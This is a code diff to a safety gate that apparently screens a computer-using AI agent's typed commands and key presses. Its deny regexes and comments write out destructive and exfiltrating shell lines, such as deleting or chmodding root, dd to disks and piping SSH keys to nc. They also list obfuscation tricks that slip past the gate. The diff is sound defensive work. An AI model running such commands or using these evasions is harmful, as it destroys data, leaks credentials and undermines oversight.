@@ -242,9 +242,67 @@ _REMOTE_SCRIPT = (
 # command.
 _RM_AT = r"(?:^|[;&|(`\s/])(?<!\bgit[ \t])(?<!\bgit[ \t]{2})rm\s++(?:-[a-qs-z]*+\s++|--(?!recursive\b)[a-z-]*+\s++)*+"
 _RM_RECURSIVE_OR_ALL = rf"{_RM_AT}(?:-[a-z]*r[a-z]*\b|--recursive\b|(?:[^\s;&|'\"`/]*+/)*+\*(?=[\s;&|)`]|$))"
+# A command at the start of a line or after ; & | ( { or a backtick, also
+# at a path (/sbin/reboot). Prose ("please reboot it") has a word before it.
+_CMD_AT = r"(?:^|[;&|(`{])[ \t]*+(?:[^\s;&|()<>`'\"{]*/)?"
+_CMD_END = r"(?=[ \t]*+(?:$|[;&|)#]))"
+# Turning the computer off or restarting it: shutdown with a time, an option
+# or nothing; reboot, halt and poweroff alone or with options; systemctl
+# poweroff, reboot or halt; init 0 or 6.
+_POWER = (
+    rf"{_CMD_AT}(?:shutdown(?:\s++(?:-[a-z]++|now\b|\+?[0-9]++\b|[0-9]{{1,2}}:[0-9]{{2}}\b)|{_CMD_END})"
+    rf"|(?:reboot|halt|poweroff)(?:\s++-|{_CMD_END})"
+    r"|systemctl\s++(?:-[\w-]++\s++)*+(?:poweroff|reboot|halt|kexec|soft-reboot)\b"
+    r"|(?:tel)?init\s++[06]\b)"
+)
+# The whole disk or home folder as the target: /, /*, ~, ~/, ~/*, $HOME,
+# ${HOME}, quoted or not.
+_ROOT_OR_HOME = r"""['"]?(?:/|~/?|\$\{?HOME\}?/?)\*?['"]?(?=[\s;&|)`]|$)"""
+# The words before the next chmod, chown or chgrp: each start reads only to
+# the next one, so the command repeated is not rescanned from every start.
+_NOT_OWNER = r"(?:(?!(?:chmod|chown|chgrp)\b)[^\s;&|]++\s++)*?"
+# chmod, chown or chgrp changing every file under it (chmod -R 777 /,
+# chown -R me ~).
+_RECURSIVE_ROOT = (
+    rf"\b(?:chmod|chown|chgrp)\s++{_NOT_OWNER}(?:-[a-z]*r[a-z]*|--recursive)\s++{_NOT_OWNER}{_ROOT_OR_HOME}"
+)
+# find deleting under the disk, a home folder or every user's folder
+# (find ~ -delete, find / -name x -exec rm {} +).
+_FIND_DELETE = (
+    r"""\bfind\s++(?:-[hlp]\s++)*+['"]?(?:/|~/?|\$\{?HOME\}?/?|/users/?|/home/?)['"]?(?=\s)"""
+    r"(?:(?!\bfind\b)[^;&|\r\n])*?\s-(?:delete\b|exec(?:dir)?\s++(?:[^\s;&|]*/)?rm\b)"
+)
+# dd writing to a device (dd of=/dev/disk0), except the null, zero, std and
+# terminal devices.
+_DD_DEVICE = r"""\bdd\b(?:(?!\bdd\b)[^;&|\r\n])*?\sof=['"]?/dev/(?!(?:null|zero|stdout|stderr|stdin|tty|fd/))"""
+# Decoded text run as a program: base64, xxd -r, openssl base64/enc -d or
+# uudecode piped into what runs it, or inside a substitution a shell runs.
+_DECODE = (
+    r"(?:\bbase64\s++(?:(?!base64\b|-[a-z]*d|--decode\b)[^\s|;&]++\s++)*+(?:-[a-z]*d[a-z]*|--decode)\b"
+    r"|\bxxd\s++(?:(?!xxd\b|-[a-z]*r)[^\s|;&]++\s++)*+-[a-z]*r|\bopenssl\s++(?:base64|enc)\b(?:(?!\bopenssl\b)[^|;&\r\n])*?\s-d\b|\buudecode\b)"
+)
+_NOT_DECODE = r"(?:(?!\b(?:base64|xxd|openssl|uudecode)\b)[^\r\n])*?"
+_DECODE_RUNS = (
+    rf"{_DECODE}{_NOT_DECODE}(?:{_PIPE}|>\()\s*+(?:{_TARGET}|{_INTERP_TARGET})"
+    rf"|{_STARTER}{_BETWEEN}{_OPEN}[^)`]*?{_DECODE}"
+)
+# A fetch's output run as the command itself: $(curl x) where a command
+# starts (x=$(curl x); $x reads as this once the variable is read).
+_RUNS_FETCH_OUTPUT = (
+    r"""(?:^|[;&|({]|\b(?:then|do|else|exec|command)\s)\s*+["']?\$\(\s*+(?:[^\s;&|()<>`]*/)?(?:curl|wget)\b"""
+)
+# A private key sent over the network: a key file under .ssh (not a .pub)
+# on the same line as a tool that sends (cat ~/.ssh/id_rsa | nc x, curl -T
+# ~/.ssh/id_rsa x). scp, sftp, rsync and ssh take keys with -i, so they are
+# not counted.
+_SSH_KEY = (
+    r"^(?=[^\r\n]*\.ssh/(?:id_[a-z0-9_]++(?!\.pub)|[\w.-]*_key(?![\w.-])|identity(?![\w.-])|\*))"
+    r"(?=[^\r\n]*(?:\b(?:nc|ncat|netcat|socat|telnet|curl|wget)\b|/dev/(?:tcp|udp)/))[^\r\n]"
+)
 DENY_TEXT = re.compile(
     r"(rm\s+-[a-z]*r[a-z]*f|rm\s+-[a-z]*f[a-z]*r|\bsudo\b|\bmkfs\b|\bdd\s+if=|:\(\)\s*\{|"
-    rf"{_RM_RECURSIVE_OR_ALL}|{_REMOTE_SCRIPT}|\bdiskutil\s+erase|csrutil\s+disable)",
+    rf"{_RM_RECURSIVE_OR_ALL}|{_REMOTE_SCRIPT}|\bdiskutil\s+erase|csrutil\s+disable|"
+    rf"{_POWER}|{_RECURSIVE_ROOT}|{_FIND_DELETE}|{_DD_DEVICE}|{_DECODE_RUNS}|{_RUNS_FETCH_OUTPUT}|{_SSH_KEY})",
     re.I | re.M,
 )
 # Match command positions (including shell wrappers and pipelines) instead
@@ -306,6 +364,21 @@ _WIN_START = rf"(?:{_WIN_START_WORD})?"
 # and if ... (for /l %i in (1,1,1) do start shutdown /s, if exist x start
 # taskkill ...): there the start word itself is required.
 _START_AFTER = r"(?:@|=\s*+|\b(?:do|call|else)\s++|\bif\s[^;&|\r\n]{0,256}?\s)"
+# cmd's own command positions inside for and if, where the command needs no
+# start word (public #3206): after the `do` that follows a
+# for's set, `) do` (for /l %i in (1,1,1) do del x), after `) else`, and
+# after an if condition: exist, defined, errorlevel or cmdextversion and
+# their argument, or two words compared with == or equ, neq, lss, leq, gtr,
+# geq (if exist x del x, if not 1==1 rd /s /q x, if /i "%a%"=="b" del x).
+# A word is quoted or runs to a blank or =; each part is read once
+# (possessive), so `if ` or `) do ` repeated never backtracks.
+_CMD_WORD = r"""(?:"[^"\r\n]*+"|[^\s"=]++)"""
+_CMD_FLOW = (
+    r"\)\s*+(?:do|else)\s++"
+    r"|\bif\s++(?:/i\s++)?(?:not\s++)?"
+    rf"(?:(?:exist|defined|errorlevel|cmdextversion)\s++{_CMD_WORD}"
+    rf"|{_CMD_WORD}(?:\s*+==\s*+|\s++(?:equ|neq|lss|leq|gtr|geq)\s++){_CMD_WORD})\s++"
+)
 # PowerShell with an encoded command, which nobody can read before it runs:
 # -EncodedCommand in any shortened form (-e, -ec, -en ... -EncodedC), also
 # quoted (-"enc") or with its value after a colon (-enc:x), after other
@@ -337,7 +410,7 @@ _INVISIBLE_MARKS = (
 )
 _MARKS = re.compile(f"[{_INVISIBLE_MARKS}]")
 WINDOWS_DENY_TEXT = re.compile(
-    rf"""(?:(?:^|[;&|({{'\r\n"]|{_WIN_SHELL})(?:\s|[{_INVISIBLE_MARKS}])*+{_WIN_START}"""
+    rf"""(?:(?:^|[;&|({{'\r\n"]|{_WIN_SHELL}|{_CMD_FLOW})(?:\s|[{_INVISIBLE_MARKS}])*+{_WIN_START}"""
     rf"""|{_START_AFTER}{_WIN_START_WORD})"""
     r"""
         @?(?:(?:[a-z]:|\$env:\w++|\$\{env:\w++\})?[^\s;&|(){}<>'":]*[\\/])?
@@ -353,6 +426,9 @@ WINDOWS_DENY_TEXT = re.compile(
           | reg(?:\.exe)?\s+(?:delete|import|restore)\b
           | vssadmin(?:\.exe)?\s+delete\b
           | wmic(?:\.exe)?\s++shadowcopy\b[^;&|\r\n]*?\bdelete\b
+          | certutil(?:\.exe)?\s[^;&|\r\n]*?[-/]urlcache\b
+          | bitsadmin(?:\.exe)?\s[^;&|\r\n]*?[-/]transfer\b
+          | mshta(?:\.exe)?(?=[\s"']|$)
           | """
     + _PS_RUNS_ENCODED
     + r"""
@@ -1466,6 +1542,166 @@ def join_continuations(text: str) -> str:
     return _CONTINUATION.sub("", re.sub(r"\\\r\n", "", text))
 
 
+# What the shell reads as blank inside an empty substitution: $( ), ` `.
+_SUBST_BLANK = frozenset(" \t\n\r\f\v")
+
+
+def _drop_empty_substitutions(text: str) -> str:
+    """The text without command substitutions that hold only blanks, which
+    expand to nothing (public #3205): s$()udo and s``udo run sudo, `| s$( )h`
+    runs sh, and so do nested ones ($($()), $(``)). A $( closes at its own
+    ), past inner ( ) pairs; a backtick closes at the next backtick. One pass,
+    linear: a group that turns out empty is cut from the output when it
+    closes, and so is a group around it that only held such groups."""
+    out: list[str] = []
+    # Open groups: the kind ("$" for $(, "(" for a plain bracket, "`"), where
+    # the group starts in `out`, and the last non-blank index before it.
+    opens: list[tuple[str, int, int]] = []
+    ticks = 0  # backtick groups open on the stack
+    last = -1  # index in `out` of the last character that is not blank
+    i, n = 0, len(text)
+    while i < n:
+        c = text[i]
+        if c == "$" and i + 1 < n and text[i + 1] == "(":
+            opens.append(("$", len(out), last))
+            out += "$("
+            last = len(out) - 1
+            i += 2
+            continue
+        if c == "`" and ticks:
+            while opens[-1][0] != "`":
+                opens.pop()
+            _, at, before = opens.pop()
+            ticks -= 1
+            if last == at:  # only the opening backtick since it opened
+                del out[at:]
+                last = before
+            else:
+                out.append(c)
+                last = len(out) - 1
+            i += 1
+            continue
+        if c == "`":
+            opens.append(("`", len(out), last))
+            ticks += 1
+            out.append(c)
+            last = len(out) - 1
+            i += 1
+            continue
+        if c == "(" and opens:
+            opens.append(("(", len(out), last))
+        elif c == ")" and opens and opens[-1][0] in "$(":
+            kind, at, before = opens.pop()
+            if kind == "$" and last == at + 1:  # only "$(" since it opened
+                del out[at:]
+                last = before
+                i += 1
+                continue
+        out.append(c)
+        if c not in _SUBST_BLANK:
+            last = len(out) - 1
+        i += 1
+    return "".join(out)
+
+
+def _flatten_substitutions(text: str) -> str:
+    """Brackets and backticks inside a command substitution read as blanks,
+    so the substitution rules in DENY_TEXT, which end a substitution at its
+    first ) or backtick, read to its real end (public #3205): `bash -c
+    "$(echo $(true); curl x)"` reads as `bash -c "$(echo   true ; curl x)"`.
+    A $(, <( or =( ends at the ) that closes it, counting the ( ) pairs in
+    it; one never closed runs to the end of the text. A backtick group ends
+    at the next backtick. Linear: each character is read once."""
+    out = list(text)
+    i, n = 0, len(text)
+    while i < n:
+        c = text[i]
+        if c == "`":
+            j = text.find("`", i + 1)
+            j = n if j < 0 else j
+            for k in range(i + 1, j):
+                if out[k] in "()":
+                    out[k] = " "
+            i = j + 1
+            continue
+        if c in "$<=" and i + 1 < n and text[i + 1] == "(":
+            depth, k = 1, i + 2
+            while k < n:
+                ch = text[k]
+                if ch == "(":
+                    depth += 1
+                    out[k] = " "
+                elif ch == ")":
+                    depth -= 1
+                    if depth == 0:
+                        break
+                    out[k] = " "
+                elif ch == "`":
+                    out[k] = " "
+                k += 1
+            i = k + 1
+            continue
+        i += 1
+    return "".join(out)
+
+
+# What the shell reads as empty or as written, for the reading below. ASCII
+# classes only, so the Rust gate (deny.rs) reads the same characters.
+# $@ and $* hold no arguments at an interactive prompt.
+_EMPTY_PARAMS = re.compile(r"\$(?:[@*]|\{[@*]\})")
+_LIT_WORDS = r"[^ \t\n\r\f\v;&|()<>'\"`$\\]+(?:[ \t]+[^ \t\n\r\f\v;&|()<>'\"`$\\]+)*"
+_LIT_VALUE = rf"(?:'([^'\n]*)'|\"([^\"$`\\\n]*)\"|({_LIT_WORDS}))"
+# $(printf rm), $(echo su), `printf sh`: the output is the words as written.
+_LITERAL_OUTPUT = re.compile(
+    rf"\$\((?:printf|echo)(?:[ \t]+-[A-Za-z]+)*[ \t]+{_LIT_VALUE}[ \t]*\)"
+    rf"|`(?:printf|echo)(?:[ \t]+-[A-Za-z]+)*[ \t]+{_LIT_VALUE}[ \t]*`"
+)
+# name=value at the start of a command: a quoted or plain word, or a command
+# substitution with no brackets inside (x=$(curl x), x="`wget -qO- x`").
+_ASSIGN = re.compile(
+    r"(?:^|[ \t\n\r\f\v;&|(])([A-Za-z_][A-Za-z0-9_]*)="
+    r"(?:'([^'\n]*)'|\"?(\$\([^()\n]*\)|`[^`\n]*`)\"?|\"([^\"$`\\\n]*)\"|([^ \t\n\r\f\v;&|()<>'\"`$\\]*))"
+)
+_VAR_USE = re.compile(r"\$\{([A-Za-z_][A-Za-z0-9_]*)\}|\$([A-Za-z_][A-Za-z0-9_]*)")
+_MAX_ASSIGNED = 64
+
+
+def _literal_output(m: re.Match) -> str:
+    return next(g for g in m.groups() if g is not None)
+
+
+def _expand_variables(text: str) -> str:
+    """Each $name and ${name} set earlier in the text as name=value read as
+    its value (r=rm; $r -rf / is rm -rf /; x=$(curl y); $x runs the fetch).
+    The last value set wins; a name set nowhere stays as written."""
+    values: dict[str, str] = {}
+    for m in _ASSIGN.finditer(text):
+        value = next((g for g in m.groups()[1:] if g is not None), "")
+        if m.group(3) is not None and value.startswith("`"):
+            # x=`curl y`; $x runs the output as $(curl y) does.
+            value = f"$({value[1:-1]})"
+        values[m.group(1)] = value
+        if len(values) >= _MAX_ASSIGNED:
+            break
+    if not values:
+        return text
+    return _VAR_USE.sub(lambda m: values.get(m.group(1) or m.group(2), m.group(0)), text)
+
+
+def substitution_reading(text: str) -> str:
+    """normalize_for_deny's added reading of what the shell substitutes:
+    $@ and $* dropped, $(printf x) and $(echo x) read as x, variables set
+    on the line read as their values, then empty substitutions dropped
+    (_drop_empty_substitutions, public #3205) and brackets inside the rest
+    blanked (_flatten_substitutions)."""
+    if "(" not in text and "`" not in text and "$" not in text:
+        return text
+    text = _EMPTY_PARAMS.sub("", text)
+    text = _LITERAL_OUTPUT.sub(_literal_output, text)
+    text = _expand_variables(text)
+    return _flatten_substitutions(_drop_empty_substitutions(text))
+
+
 def normalize_for_deny(text: str) -> str:
     """Undo shell obfuscation for the deny check only; the typed text is unchanged."""
     out = re.sub(r"\$\{IFS\}|\$IFS", " ", text)
@@ -1502,14 +1738,28 @@ def normalize_for_deny(text: str) -> str:
                 )
             ]
         )
-    done = []
-    for r in readings:
-        r = re.sub(r"""(['"])([\w./-]*)\1""", r"\2", r)
-        # The shell drops a backslash before a letter, digit, - . or /: s\udo
-        # runs sudo and rm \-rf / runs rm -rf /. Not before _: sudo\_ is the
-        # word sudo_, and keeping the backslash still reads it as sudo.
-        done.append(re.sub(r"\\(?=[A-Za-z0-9./-])", "", r))
-    return READINGS_SEP.join(dict.fromkeys(done))
+    readings = list(readings)
+    done = list(dict.fromkeys(_unquoted(r) for r in readings))
+    # Each reading also comes read with empty substitutions dropped and
+    # brackets inside substitutions blanked (substitution_reading, public
+    # #3205): more readings, so they can only add a deny. They come first,
+    # and only those that differ from every reading above: the text main
+    # gave is the end of this one, so every match it had is still found. A
+    # substitution rule scans from each $( to the end of the joined text;
+    # these hold few open groups, so `sh$(` repeated to the type cap is
+    # about as slow as without them.
+    extra = dict.fromkeys(_unquoted(substitution_reading(r)) for r in readings)
+    return READINGS_SEP.join([r for r in extra if r not in done] + done)
+
+
+def _unquoted(r: str) -> str:
+    """One reading with quotes around plain words and backslash escapes
+    undone, as the shell does (normalize_for_deny)."""
+    r = re.sub(r"""(['"])([\w./-]*)\1""", r"\2", r)
+    # The shell drops a backslash before a letter, digit, - . or /: s\udo
+    # runs sudo and rm \-rf / runs rm -rf /. Not before _: sudo\_ is the
+    # word sudo_, and keeping the backslash still reads it as sudo.
+    return re.sub(r"\\(?=[A-Za-z0-9./-])", "", r)
 
 
 def normalize_for_deny_v1(text: str) -> str:
@@ -1648,6 +1898,20 @@ WINDOWS_SEND_COMBOS = [{"control", "return"}, {"option", "s"}]
 # element (the table element of the last `focus #N` / `type #N`, and the
 # client's `ax_focus` report).
 FOCUS_KEYS = {"return", "space"}
+# Control+M and Control+J type a carriage return and a line feed, and
+# Control+O runs the line in a shell (bash and zsh): each submits a terminal
+# line or a field like Return does. Matched with sides folded
+# (rightcontrol is control) and with keys already held.
+RETURN_CHORDS = [{"control", "m"}, {"control", "j"}, {"control", "o"}]
+
+
+def return_chord(keys: Iterable[str]) -> bool:
+    """`keys` down together put Return down: Return itself, with any
+    modifiers, or a RETURN_CHORDS chord."""
+    down = {_unside(k) for k in keys}
+    return "return" in down or any(c <= down for c in RETURN_CHORDS)
+
+
 SAFE_KEYS = {"up", "down", "left", "right", "tab", "escape", "pageup", "pagedown", "home", "end"}
 # Delete (Backspace) and Forward Delete erase text in a text input, and delete
 # what is selected everywhere else: a mail in Mail, an event in Calendar, a
@@ -1663,6 +1927,10 @@ DELETE_REASON = "where Delete may delete what is selected"
 # message, submit a form or post: a chat composer is a text area like any
 # other.
 TEXT_INPUT_ROLES = {"AXTextField", "AXTextArea", "AXSearchField", "AXComboBox", "field", "combobox", "document"}
+# A terminal as its own role (Linux AT-SPI "terminal"): Return there runs the
+# line. Kept apart from TEXT_INPUT_ROLES, where Delete only erases text: in
+# a terminal the Delete floor still asks as before.
+TERMINAL_ROLES = {"terminal"}
 # Single-line inputs, where a search or address field's Return only searches
 # or opens the address. A text area or document is never one of these.
 SINGLE_LINE_ROLES = {"AXTextField", "AXSearchField", "AXComboBox", "field", "combobox"}
@@ -1707,12 +1975,14 @@ def submits_one_line(text: str) -> bool:
     return not _SCRIPT_SCHEME.match("".join(ch for ch in body if unicodedata.category(ch) != "Cf"))
 
 
-def presses_return(cmd: Command) -> bool:
+def presses_return(cmd: Command, held: Iterable[str] = ()) -> bool:
     """`press` or `hold` of Return, with or without modifiers (Enter is the
-    same key: commands.py maps it to return)."""
+    same key: commands.py maps it to return), or of a chord that submits
+    like it (RETURN_CHORDS: Control+M, Control+J, Control+O), also with
+    Control already held (`held`)."""
     if cmd.verb == "press":
-        return "return" in cmd.args["keys"]
-    return cmd.verb == "hold" and cmd.args.get("key") == "return"
+        return return_chord([*cmd.args["keys"], *held])
+    return cmd.verb == "hold" and return_chord([str(cmd.args.get("key")), *held])
 
 
 def search_or_address_field(el: dict) -> bool:
@@ -1791,6 +2061,118 @@ CHAT_LIKE = re.compile(
 # A terminal view (an editor's built-in terminal, a debug console): Return
 # runs the line, as in Terminal.app.
 TERMINAL_LIKE = re.compile(r"(?i)\b(terminal|console|shell|bash|zsh|fish|powershell|pwsh|cmd|ssh|tty)\b")
+# Terminal apps (macOS bundle ids, lowercase): any text area or document in
+# one is the terminal.
+TERMINAL_APPS = frozenset(
+    {
+        "com.apple.terminal",
+        "com.googlecode.iterm2",
+        "dev.warp.warp-stable",
+        "net.kovidgoyal.kitty",
+        "org.alacritty",
+        "io.alacritty",
+        "com.github.wez.wezterm",
+        "co.zeit.hyper",
+        "com.mitchellh.ghostty",
+    }
+)
+# Front apps where a Return with unknown focus may run a shell line (macOS
+# bundle ids, lowercase, matched whole after case folding, never as a
+# substring): there it asks whatever the confirmations setting
+# (SafetyGate._submits_unseen). The terminal apps above, editors and IDEs with
+# a built-in terminal, and remote desktop, screen sharing and virtual machine
+# apps, where a Return can run a remote or guest shell. With any other known
+# front app an unknown-focus Return follows the confirmations switch, as on
+# main; with no front app known it asks.
+SHELL_LINE_APPS = TERMINAL_APPS | frozenset(
+    {
+        # Editors and IDEs with a built-in terminal.
+        "com.microsoft.vscode",
+        "com.microsoft.vscodeinsiders",
+        "com.vscodium",
+        "com.todesktop.230313mzl4w4u92",  # Cursor
+        "com.exafunction.windsurf",
+        "dev.zed.zed",
+        "com.panic.nova",
+        "com.jetbrains.intellij",
+        "com.jetbrains.intellij.ce",
+        "com.jetbrains.pycharm",
+        "com.jetbrains.pycharm.ce",
+        "com.jetbrains.webstorm",
+        "com.jetbrains.goland",
+        "com.jetbrains.clion",
+        "com.jetbrains.rider",
+        "com.jetbrains.phpstorm",
+        "com.jetbrains.rubymine",
+        "com.jetbrains.datagrip",
+        "com.google.android.studio",
+        "org.gnu.emacs",
+        "org.vim.macvim",
+        # Remote desktop, screen sharing and virtual machines.
+        "com.apple.screensharing",
+        "com.microsoft.rdc.macos",
+        "com.microsoft.rdc.mac",
+        "com.realvnc.vncviewer",
+        "com.teamviewer.teamviewer",
+        "com.philandro.anydesk",
+        "com.p5sys.jump.mac.viewer",
+        "tv.parsec.www",
+        "com.parallels.desktop.console",
+        "com.vmware.fusion",
+        "com.utmapp.utm",
+    }
+)
+
+
+def may_run_shell_line(app: str | None) -> bool:
+    """A Return with unknown focus may run a shell line in the front app
+    `app` (a bundle id): none is known, or it is one of SHELL_LINE_APPS."""
+    return not app or app.casefold() in SHELL_LINE_APPS
+
+
+def terminal_view(el: object, app: str | None = None) -> bool:
+    """A terminal: the role says so (TERMINAL_ROLES), or a text input in a
+    terminal app (`app`, the bundle id), or one that, or whose surroundings,
+    read like a terminal (TERMINAL_LIKE: a Terminal text area, an editor's
+    terminal panel, a PowerShell window)."""
+    if not isinstance(el, dict):
+        return False
+    role = str(el.get("role") or "")
+    if role in TERMINAL_ROLES:
+        return True
+    if role not in TEXT_INPUT_ROLES and role not in MULTILINE_ROLES:
+        return False
+    if (app or "").lower() in TERMINAL_APPS:
+        return True
+    return any(TERMINAL_LIKE.search(n.replace("_", " ")) for n in element_surroundings(el))
+
+
+# Roles where Return picks or presses what is selected and runs no line: a
+# list, table, tree or menu and their rows, a button, a tab. Lowercase,
+# without macOS's AX.
+NO_LINE_ROLES = frozenset(
+    {
+        "list", "outline", "table", "tree", "browser", "row", "outlinerow", "cell", "listitem", "list item",
+        "treeitem", "tree item", "menu", "menubar", "menubaritem", "menuitem", "menu item", "button",
+        "push button", "pushbutton", "checkbox", "check box", "radiobutton", "radio button", "popupbutton",
+        "tab", "tabgroup", "page tab", "page tab list", "link",
+    }
+)  # fmt: skip
+
+
+def runs_line(el: object, app: str | None = None) -> bool:
+    """Whether Return at the element may run a line the gate did not see
+    typed: anything but a NO_LINE_ROLES element or a single-line field
+    (SINGLE_LINE_ROLES, where Return searches or opens an address) that is
+    not a terminal's (terminal_view). An element without a role counts."""
+    if not isinstance(el, dict):
+        return True
+    if terminal_view(el, app):
+        return True
+    if str(el.get("role") or "") in SINGLE_LINE_ROLES:
+        return False
+    role = str(el.get("role") or "").lower().replace("_", " ")
+    return (role[2:] if role.startswith("ax") else role) not in NO_LINE_ROLES
 
 
 def element_surroundings(el: dict) -> list[str]:
@@ -1832,9 +2214,10 @@ def return_may_send(el: object, app: str | None = None) -> bool:
 
 
 def is_focus_key(cmd: Command) -> bool:
-    """`press` or `hold` of Space or Return: it presses whatever has focus."""
+    """`press` or `hold` of Space or Return, or a press of a chord that
+    submits like Return (RETURN_CHORDS): it presses whatever has focus."""
     if cmd.verb == "press":
-        return bool(set(cmd.args["keys"]) & FOCUS_KEYS)
+        return bool(set(cmd.args["keys"]) & FOCUS_KEYS) or return_chord(cmd.args["keys"])
     return cmd.verb == "hold" and cmd.args.get("key") in FOCUS_KEYS
 
 
@@ -1915,9 +2298,6 @@ def _tab_then_press(text: str) -> bool:
 # asks.
 TYPED_LINE_CAP = 4000
 TYPED_LINE_NOTE = " (the whole typed line)"
-# Control+M is a carriage return and Control+J a line feed in a terminal: both
-# run the line like Return.
-RETURN_CHORDS = [{"control", "m"}, {"control", "j"}]
 
 
 @dataclass
@@ -1927,6 +2307,33 @@ class TypedLine:
 
     text: str = ""
     overflow: bool = False
+    # A key changed the line where the gate cannot follow (UNSEEN_KEY_CHORDS:
+    # history recall, a paste, a cursor move): `text` is not what Return runs.
+    unknown: bool = False
+
+
+# Keys after which the line typed so far is not what Return will run: a
+# history recall (Up, Down, Control+P, Control+N, a Control+R search), a
+# paste (Cmd+V, Control+V, Control+Shift+V, Control+Y's yank),
+# and a cursor move, after which typed text lands mid-line (Left, Right,
+# Home, End, Control+A, E, B or F, Option or Cmd with an arrow, Option+B or F).
+UNSEEN_KEYS = frozenset({"up", "down", "left", "right", "home", "end"})
+UNSEEN_KEY_CHORDS = [
+    *({"control", k} for k in ("p", "n", "r", "a", "e", "b", "f", "y", "v")),
+    {"cmd", "v"},
+    {"option", "b"},
+    {"option", "f"},
+]
+
+
+def leaves_line_unseen(keys: Iterable[str]) -> bool:
+    """Keys down together that recall, paste or move the caret in a line
+    (UNSEEN_KEYS, UNSEEN_KEY_CHORDS), with sides folded."""
+    down = {_unside(k) for k in keys}
+    return bool(down & UNSEEN_KEYS) or any(c <= down for c in UNSEEN_KEY_CHORDS)
+
+
+UNSEEN_LINE_REASON = "the line was recalled, pasted or edited with keys the gate cannot follow"
 
 
 def line_after(text: str) -> str | None:
@@ -2076,8 +2483,15 @@ SENSITIVE_FIELD = re.compile(rf"{_SENSITIVE_LATIN}|{_SENSITIVE_OTHER}|\b(pin|key
 # `readings()` copy of the names of what the action lands on (the element,
 # its dialog, the focused field), never on typed text. Sends and deletes are
 # not here: they follow the confirmations switch.
+# A password name may be spelled apart (Pass code, pass-phrase, pass_word,
+# pass.word, Pass-wort) or the Unix way (passwd, passwd2, user_passwd); a
+# separator is one space, dot, hyphen or underscore (public #3254). Words
+# that only start with pass (passport, passenger, passive) or end with it
+# (compass, bypass) are not names for one.
+_PASS_SEP = r"[ ._-]?"
 _CREDENTIAL_NAMES = (
-    r"\bpass(?:word|code|phrase|wort)s?\b|\bpwd\b|\b(?:enter (?:your |the )?)?pin (?:code|number)\b|\benter (?:your |the )?pin\b|"
+    rf"\bpass{_PASS_SEP}(?:word|code|phrase|wort)s?\b|\bpasswd\d*\b|\bpwd\b|"
+    r"\b(?:enter (?:your |the )?)?pin (?:code|number)\b|\benter (?:your |the )?pin\b|"
     r"kennw|wachtw|contrase|\bsenha|mot de passe|"
     r"\b(?:user ?name|login|log ?in|logon|sign ?in|signin|credentials?|apple ?id)\b|"
     r"benutzername|\bidentifiant|nom d'utilisateur|nombre de usuario|nome utente|gebruikersnaam|nazwa uzytkownika|"
@@ -2198,10 +2612,12 @@ ALWAYS_ASK_NAMES = (
 _PIN = re.compile(r"\bPIN\b")
 # Names that carry an always-ask word but do not enter credentials, sign or
 # pay: forgotten-password links, show/hide password toggles, and checking
-# out a branch. Taken out of the name before matching.
+# out a branch. Taken out of the name before matching. A password spelled
+# apart reads the same way here as in _CREDENTIAL_NAMES ("Forgot pass code?",
+# "Show pass-word"): those names asked for nothing before public #3254.
 _NOT_ALWAYS = re.compile(
-    r"\bforgot(?:ten)? (?:your |my |the )?(?:password|passcode|user ?name|login|pin)\b\??"
-    r"|\b(?:show|hide|reveal|view) (?:the )?password\b"
+    rf"\bforgot(?:ten)? (?:your |my |the )?(?:pass{_PASS_SEP}(?:word|code)|user ?name|login|pin)\b\??"
+    rf"|\b(?:show|hide|reveal|view) (?:the )?pass{_PASS_SEP}word\b"
     r"|\bcheck ?-?out (?:a |the |this )?(?:new )?(?:branch|tag|commit|revision|files?|remote|pr|pull request)\b"
     r"|\bgit checkout\b",
     re.I,
@@ -2269,8 +2685,8 @@ _NAV_ROLES = {
 _FIELD_ROLES = {"textfield", "textarea", "searchfield", "combobox", "securetextfield", "field", "document"}
 _NAV_NOUNS = re.compile(
     r"\b(?:payments|payment (?:methods?|settings|history|options|details|info(?:rmation)?|successful|received|"
-    r"failed|pending|due)|passwords|passcodes|passkeys?|login items?|apple id|credentials|user ?names|"
-    r"signatures|subscriptions|purchases|purchased|billing)\b",
+    rf"failed|pending|due)|pass{_PASS_SEP}words|pass{_PASS_SEP}codes|passkeys?|login items?|apple id|credentials|"
+    r"user ?names|signatures|subscriptions|purchases|purchased|billing)\b",
     re.I,
 )
 _PRESS_ONLY = re.compile(
@@ -2433,10 +2849,14 @@ def _named(el: dict, kind: str) -> tuple[list[str], tuple[re.Pattern, ...]]:
     if kind == "cell":
         return [], ()
     if kind == "field":
-        own = [v.strip() for k in NAME_KEYS if isinstance(v := el.get(k), str) and v.strip()]
-        if element_role(el) == "searchfield" or any(_FREE_TEXT.match(n) for n in own):
+        if element_role(el) == "searchfield":
             return [], ()
-        return own, (_PRESS_ONLY,)
+        # A name that invites free text ("Write here...", "Search") is what
+        # the user types about, not what the field is; the field's other
+        # names still count, so a field titled "Password" with a "Write
+        # here..." placeholder asks (public #3208).
+        own = [v.strip() for k in NAME_KEYS if isinstance(v := el.get(k), str) and v.strip()]
+        return [n for n in own if not _FREE_TEXT.match(n)], (_PRESS_ONLY,)
     if kind == "text":
         return element_names(el), (_NAV_NOUNS, _CREDENTIALS_MASK)
     if kind == "nav":
@@ -2680,15 +3100,18 @@ def _breaks_then_goes_on(text: str) -> bool:
 
 def lands_blind(cmd: Command) -> bool:
     """A line that lands on something the brain names from the screen: a
-    pixel click, double click or drag, holding or releasing the mouse, and
-    Space or Return (pressed, held or typed) on whatever has focus. Element
-    lines carry their element; a scroll, a move or a shortcut presses
-    nothing."""
+    pixel click, double click or drag, holding or releasing the mouse, Space
+    or Return (pressed or held) on whatever has focus, and any typed text
+    there: one word with no space still lands in a field the gate cannot
+    name, which may be a password field (public #3208). Element lines carry
+    their element; a scroll, a move or a shortcut presses nothing."""
     v, a = cmd.verb, cmd.args
     if v in ("click", "double", "drag"):
         return True
     if v in ("hold", "release") and a.get("key") in ("mouse", "all"):
         return True
+    if v in TEXT_VERBS:
+        return command_element(cmd) is None
     return presses_focus(cmd) and command_element(cmd) is None
 
 
@@ -2845,6 +3268,12 @@ class SafetyGate:
         # lines assess let through, by id until finalize, and whether a line
         # of this task typed or pasted anything (then cmd+w asks again).
         self._close_tab_lines: dict[int, Command] = {}
+        # Returns assess found going to an element that runs no unseen line
+        # (runs_line: a list, a button, a search or address field), by id
+        # until finalize: a recall, paste or cursor key before it
+        # (typed_unknown) moved a selection or filled a field there, and
+        # line_check does not ask for it.
+        self._no_line_returns: dict[int, Command] = {}
         self.typed_in_task = False
         # Typed since the last Return (TYPED_LINE_CAP); updated in finalize.
